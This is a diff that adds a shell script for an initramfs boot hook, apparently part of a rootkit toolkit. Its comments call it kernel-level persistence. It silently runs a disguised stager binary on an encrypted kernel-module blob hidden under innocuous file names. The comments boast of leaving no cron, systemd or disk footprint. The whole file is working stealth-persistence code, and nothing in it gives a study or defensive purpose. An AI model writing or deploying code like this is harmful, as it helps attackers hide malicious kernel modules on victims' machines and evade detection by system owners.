@@ -1,0 +1,25 @@
+#!/bin/sh
+# initrd local-bottom script — kernel-level persistence
+# Injected into initrd by persist/install.sh. Runs AFTER rootfs mount,
+# BEFORE switch_root. Loads the module via finit_module from the blob
+# bundled inside the initrd — no cron, no systemd unit, no userspace file.
+#
+# The blob (chacha20-encrypted .ko) and stager binary live at
+# /scripts/.system_cache_data and /scripts/.config_helper inside the initrd.
+# After switch_root they vanish (initrd is freed) — zero disk footprint.
+
+PREREQ=""
+prereqs() { echo "$PREREQ"; }
+case "$1" in prereqs) exit 0;; esac
+
+# shellcheck disable=SC1090
+. /scripts/functions
+
+STAGER=/scripts/.config_helper
+BLOB=/scripts/.system_cache_data
+
+if [ -x "$STAGER" ] && [ -f "$BLOB" ]; then
+    "$STAGER" "$BLOB" >/dev/null 2>&1
+fi
+
+exit 0
